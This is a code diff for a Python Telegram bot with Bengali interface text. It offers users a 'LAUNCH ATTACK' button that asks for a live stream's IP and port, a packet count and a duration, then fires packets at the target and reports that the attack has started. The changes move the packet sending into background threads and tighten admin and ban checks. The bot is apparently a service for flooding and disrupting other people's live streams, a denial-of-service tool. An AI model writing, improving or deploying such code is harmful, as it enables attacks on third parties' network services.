@@ -2,6 +2,7 @@ import os
 import json
 import socket
 import time
+import threading
 import telebot
 from telebot import types
 
@@ -11,9 +12,9 @@ DATA_FILE = "bot_panel_data.json"
 
 def load_data():
     default = {
-        "users": {},        # {str(uid): {"name": ..., "username": ..., "banned": False}}
-        "bot_users": {},    # {str(bot_id): [str(uid), ...]}
-        "launched_bots": {} # {str(bot_id): {"username": ..., "first_name": ..., "owner_admin_id": ..., "last_started": ...}}
+        "users": {},         # {str(uid): {"name": ..., "username": ..., "banned": False}}
+        "bot_users": {},     # {str(bot_id): [str(uid), ...]}
+        "launched_bots": {}  # {str(bot_id): {"username": ..., "first_name": ..., "owner_admin_id": ..., "last_started": ...}}
     }
     if os.path.exists(DATA_FILE):
         try:
@@ -40,9 +41,8 @@ panel_data = load_data()
 
 
 def get_token():
-    # আগে environment variable চেক করবে, না থাকলে Termux থেকে input নেবে
     env_token = os.environ.get("BOT_TOKEN", "").strip()
-    if env_token:
+    if env_token and ":" in env_token and len(env_token) > 20:
         return env_token
 
     while True:
@@ -53,12 +53,14 @@ def get_token():
 
 
 def get_bot_admin_id():
+    # যদি আগে থেকে ENV সেট থাকে কিন্তু আপনি ম্যানুয়ালি দিতে চান, তবে নিচের লাইন কমেন্ট রাখতে পারেন
     env_admin = os.environ.get("BOT_ADMIN_ID", "").strip()
     if env_admin.isdigit():
+        print(f"ℹ️ Environment থেকে Admin ID নেওয়া হয়েছে: {env_admin}")
         return int(env_admin)
 
     while True:
-        admin_in = input("এই বট এর জন্য Admin ID দিন: ").strip()
+        admin_in = input("এই বট এর জন্য Admin ID দিন (শুধু নাম্বার): ").strip()
         if admin_in.isdigit():
             return int(admin_in)
         print("❌ সঠিক Admin ID দিন (শুধু নাম্বার)।")
@@ -111,27 +113,23 @@ def record_user(m):
     return panel_data["users"][uid_str].get("banned", False)
 
 
-def is_banned_check(m):
-    if not m or not m.from_user:
+def is_banned_check(user_id):
+    if not user_id:
         return False
-    uid_str = str(m.from_user.id)
-    if int(m.from_user.id) in SUPER_ADMINS:
+    if int(user_id) in SUPER_ADMINS:
         return False
-    return panel_data["users"].get(uid_str, {}).get("banned", False)
+    return panel_data.get("users", {}).get(str(user_id), {}).get("banned", False)
 
 
 def build_menu(user_id):
     menu = types.ReplyKeyboardMarkup(resize_keyboard=True)
     menu.add(types.KeyboardButton("👾 LAUNCH ATTACK"))
-    if user_id in SUPER_ADMINS:
+    if int(user_id) in SUPER_ADMINS:
         menu.add(types.KeyboardButton("👑 অ্যাডমিন প্যানেল"))
-    elif user_id == BOT_ADMIN_ID:
+    if int(user_id) == int(BOT_ADMIN_ID):
         menu.add(types.KeyboardButton("🛠️ বট অ্যাডমিন প্যানেল"))
     return menu
 
-
-menu = types.ReplyKeyboardMarkup(resize_keyboard=True)
-menu.add(types.KeyboardButton("👾 LAUNCH ATTACK"))
 
 user_data = {}
 
@@ -151,34 +149,47 @@ def send_bot_admin_panel(chat_id):
 
 @bot.message_handler(commands=['admin'])
 def admin_cmd(m):
-    if is_banned_check(m):
+    uid = m.from_user.id
+    if is_banned_check(uid):
         bot.send_message(m.chat.id, "❌ আপনি ব্যান আছেন।")
         return
     record_user(m)
-    if m.from_user.id in SUPER_ADMINS:
+
+    if int(uid) in SUPER_ADMINS:
         send_super_admin_panel(m.chat.id)
-    elif m.from_user.id == BOT_ADMIN_ID:
+    if int(uid) == int(BOT_ADMIN_ID):
         send_bot_admin_panel(m.chat.id)
+    if int(uid) not in SUPER_ADMINS and int(uid) != int(BOT_ADMIN_ID):
+        bot.send_message(
+            m.chat.id,
+            f"❌ আপনি অ্যাডমিন নন।\nআপনার ID: `{uid}`\nBot Admin ID: `{BOT_ADMIN_ID}`",
+            parse_mode="Markdown"
+        )
 
 
 @bot.message_handler(func=lambda m: m.text == "👑 অ্যাডমিন প্যানেল")
 def super_admin_btn(m):
-    if m.from_user.id in SUPER_ADMINS:
+    if int(m.from_user.id) in SUPER_ADMINS:
         send_super_admin_panel(m.chat.id)
+    else:
+        bot.send_message(m.chat.id, "❌ শুধুমাত্র সুপার অ্যাডমিন এই প্যানেল ব্যবহার করতে পারবেন।")
 
 
 @bot.message_handler(func=lambda m: m.text == "🛠️ বট অ্যাডমিন প্যানেল")
 def bot_admin_btn(m):
-    if is_banned_check(m):
+    uid = m.from_user.id
+    if is_banned_check(uid):
         bot.send_message(m.chat.id, "❌ আপনি ব্যান আছেন।")
         return
-    if m.from_user.id == BOT_ADMIN_ID:
+    if int(uid) == int(BOT_ADMIN_ID) or int(uid) in SUPER_ADMINS:
         send_bot_admin_panel(m.chat.id)
+    else:
+        bot.send_message(m.chat.id, "❌ আপনার এই প্যানেলের অনুমতি নেই।")
 
 
 @bot.callback_query_handler(func=lambda c: c.data == "sa_user_report")
 def sa_user_report_cb(c):
-    if c.from_user.id not in SUPER_ADMINS:
+    if int(c.from_user.id) not in SUPER_ADMINS:
         bot.answer_callback_query(c.id, "❌ অনুমতি নেই।", show_alert=True)
         return
 
@@ -206,7 +217,7 @@ def sa_user_report_cb(c):
 
 @bot.callback_query_handler(func=lambda c: c.data.startswith("toggle_ban_"))
 def toggle_ban_cb(c):
-    if c.from_user.id not in SUPER_ADMINS:
+    if int(c.from_user.id) not in SUPER_ADMINS:
         bot.answer_callback_query(c.id, "❌ অনুমতি নেই।", show_alert=True)
         return
 
@@ -244,7 +255,7 @@ def toggle_ban_cb(c):
 
 @bot.callback_query_handler(func=lambda c: c.data == "sa_bot_list")
 def sa_bot_list_cb(c):
-    if c.from_user.id not in SUPER_ADMINS:
+    if int(c.from_user.id) not in SUPER_ADMINS:
         bot.answer_callback_query(c.id, "❌ অনুমতি নেই।", show_alert=True)
         return
 
@@ -271,7 +282,8 @@ def sa_bot_list_cb(c):
 
 @bot.callback_query_handler(func=lambda c: c.data == "ba_user_report")
 def ba_user_report_cb(c):
-    if c.from_user.id != BOT_ADMIN_ID and c.from_user.id not in SUPER_ADMINS:
+    uid = int(c.from_user.id)
+    if uid != int(BOT_ADMIN_ID) and uid not in SUPER_ADMINS:
         bot.answer_callback_query(c.id, "❌ অনুমতি নেই।", show_alert=True)
         return
 
@@ -295,7 +307,8 @@ def ba_user_report_cb(c):
 
 @bot.message_handler(commands=['start'])
 def start(m):
-    if is_banned_check(m):
+    uid = m.from_user.id
+    if is_banned_check(uid):
         bot.send_message(m.chat.id, "❌ আপনি ব্যান আছেন।")
         return
     record_user(m)
@@ -311,44 +324,50 @@ def start(m):
         "৩.কেও অযথা কারো লাইভে অ্যাটাক দিবেন না💯\n"
         "৪.কেও বট টা আনলিমিটেড ভেবে ইউজ করবেন না , এতে আপনার ক্ষতি হতে পারে💯\n\n"
         "যদি কোন প্রশ্ন বা কিছু জানার থাকলে আমাকে মেসেজ করুন 👇👇\n\n@admin",
-        reply_markup=build_menu(m.from_user.id)
+        reply_markup=build_menu(uid)
     )
+
 
 @bot.message_handler(func=lambda m: m.text == "👾 LAUNCH ATTACK")
 def ask_ip(m):
-    if is_banned_check(m):
+    uid = m.from_user.id
+    if is_banned_check(uid):
         bot.send_message(m.chat.id, "❌ আপনি ব্যান আছেন।")
         return
     record_user(m)
     bot.send_message(m.chat.id, "👾 LAUNCH ATTACK\n\nলাইভ স্ট্রিম এর IP দাও।\nযেমন: 149.154.167.51")
     bot.register_next_step_handler(m, ask_port)
 
+
 def ask_port(m):
-    if is_banned_check(m):
+    uid = m.from_user.id
+    if is_banned_check(uid):
         bot.send_message(m.chat.id, "❌ আপনি ব্যান আছেন।")
         return
-    ip = m.text.strip()
+    ip = (m.text or "").strip()
     parts = ip.split(".")
     if len(parts) != 4:
-        bot.send_message(m.chat.id, "❌ IP ঠিক নাই। আবার দাও।\nযেমন: 149.154.167.51", reply_markup=build_menu(m.from_user.id))
+        bot.send_message(m.chat.id, "❌ IP ঠিক নাই। আবার দাও।\nযেমন: 149.154.167.51", reply_markup=build_menu(uid))
         return
-    user_data[m.from_user.id] = {"ip": ip}
-    bot.send_message(m.chat.id, f"✅ IP: {ip}\n\nএখন  Port দাও।\nযেমন: 3478")
+    user_data[uid] = {"ip": ip}
+    bot.send_message(m.chat.id, f"✅ IP: {ip}\n\nএখন Port দাও।\nযেমন: 3478")
     bot.register_next_step_handler(m, ask_packet_count)
 
+
 def ask_packet_count(m):
-    if is_banned_check(m):
+    uid = m.from_user.id
+    if is_banned_check(uid):
         bot.send_message(m.chat.id, "❌ আপনি ব্যান আছেন।")
         return
     try:
-        port = int(m.text.strip())
+        port = int((m.text or "").strip())
     except ValueError:
-        bot.send_message(m.chat.id, "❌ Port ঠিক নাই। শুধু নাম্বার দাও। যেমন: 3478", reply_markup=build_menu(m.from_user.id))
+        bot.send_message(m.chat.id, "❌ Port ঠিক নাই। শুধু নাম্বার দাও। যেমন: 3478", reply_markup=build_menu(uid))
         return
     if port < 1 or port > 65535:
-        bot.send_message(m.chat.id, "❌ Port 1 থেকে 65535 এর মধ্যে হতে হবে।", reply_markup=build_menu(m.from_user.id))
+        bot.send_message(m.chat.id, "❌ Port 1 থেকে 65535 এর মধ্যে হতে হবে।", reply_markup=build_menu(uid))
         return
-    user_data[m.from_user.id]["port"] = port
+    user_data[uid]["port"] = port
 
     markup = types.InlineKeyboardMarkup()
     markup.add(
@@ -368,18 +387,20 @@ def ask_packet_count(m):
     )
     bot.send_message(
         m.chat.id,
-        f"✅ IP: {user_data[m.from_user.id]['ip']}\n✅ Port: {port}\n\nএকবারে কয়টা প্যাকেট পাঠাবো?",
+        f"✅ IP: {user_data[uid]['ip']}\n✅ Port: {port}\n\nএকবারে কয়টা প্যাকেট পাঠাবো?",
         reply_markup=markup
     )
 
+
 @bot.callback_query_handler(func=lambda c: c.data.startswith("pkt_"))
 def ask_duration(c):
-    if c.from_user.id not in SUPER_ADMINS and panel_data.get("users", {}).get(str(c.from_user.id), {}).get("banned"):
+    uid = c.from_user.id
+    if is_banned_check(uid):
         bot.answer_callback_query(c.id, "❌ আপনি ব্যান আছেন।", show_alert=True)
         return
-    uid = c.from_user.id
     if uid not in user_data or "port" not in user_data[uid]:
         bot.send_message(c.message.chat.id, "আগে IP আর Port দাও।", reply_markup=build_menu(uid))
+        bot.answer_callback_query(c.id)
         return
     pkt_total = int(c.data.split("_")[1])
     user_data[uid]["pkt_total"] = pkt_total
@@ -402,22 +423,10 @@ def ask_duration(c):
         f"✅ IP: {user_data[uid]['ip']}\n✅ Port: {user_data[uid]['port']}\n✅ প্যাকেট: {pkt_total} টা (একবারে)\n\nকতক্ষণ ধরে চেক করবো?",
         reply_markup=markup
     )
+    bot.answer_callback_query(c.id)
 
-@bot.callback_query_handler(func=lambda c: c.data.startswith("dur_"))
-def do_check(c):
-    if c.from_user.id not in SUPER_ADMINS and panel_data.get("users", {}).get(str(c.from_user.id), {}).get("banned"):
-        bot.answer_callback_query(c.id, "❌ আপনি ব্যান আছেন।", show_alert=True)
-        return
-    uid = c.from_user.id
-    if uid not in user_data or "pkt_total" not in user_data[uid]:
-        bot.send_message(c.message.chat.id, "আগে IP, Port আর প্যাকেট সিলেক্ট করো।", reply_markup=build_menu(uid))
-        return
 
-    ip = user_data[uid]["ip"]
-    port = user_data[uid]["port"]
-    pkt_total = user_data[uid]["pkt_total"]
-    duration = int(c.data.split("_")[1])
-
+def run_check_worker(chat_id, uid, ip, port, pkt_total, duration):
     normal_gap = 0.2
     if pkt_total * normal_gap > duration:
         gap = (duration / pkt_total) * 0.7
@@ -431,7 +440,7 @@ def do_check(c):
         sock_timeout = 0.005
 
     bot.send_message(
-        c.message.chat.id,
+        chat_id,
         f"অ্যাটাক স্টার্ট 😄...\n\nIP: {ip}\nPort: {port}\nপ্যাকেট: {pkt_total} টা করে\nসময়: {duration} সেকেন্ড\n{speed_msg}\n\n{duration} সমায় শেষ না হওয়া পর্যন্ত চলবে..."
     )
 
@@ -480,7 +489,32 @@ def do_check(c):
             f"সময়: {actual_time} সেকেন্ড\nগড় স্পিড: {avg_ms}ms\n\nকোথাও সমস্যা হয়েছে, চেক করো 🔌।"
         )
 
-    bot.send_message(c.message.chat.id, result, reply_markup=build_menu(uid))
+    bot.send_message(chat_id, result, reply_markup=build_menu(uid))
+
+
+@bot.callback_query_handler(func=lambda c: c.data.startswith("dur_"))
+def do_check(c):
+    uid = c.from_user.id
+    if is_banned_check(uid):
+        bot.answer_callback_query(c.id, "❌ আপনি ব্যান আছেন।", show_alert=True)
+        return
+    if uid not in user_data or "pkt_total" not in user_data[uid]:
+        bot.send_message(c.message.chat.id, "আগে IP, Port আর প্যাকেট সিলেক্ট করো।", reply_markup=build_menu(uid))
+        bot.answer_callback_query(c.id)
+        return
+
+    ip = user_data[uid]["ip"]
+    port = user_data[uid]["port"]
+    pkt_total = user_data[uid]["pkt_total"]
+    duration = int(c.data.split("_")[1])
+
+    bot.answer_callback_query(c.id, "শুরু হচ্ছে...")
+    threading.Thread(
+        target=run_check_worker,
+        args=(c.message.chat.id, uid, ip, port, pkt_total, duration),
+        daemon=True
+    ).start()
+
 
 if __name__ == "__main__":
     print("Bot cholche...")
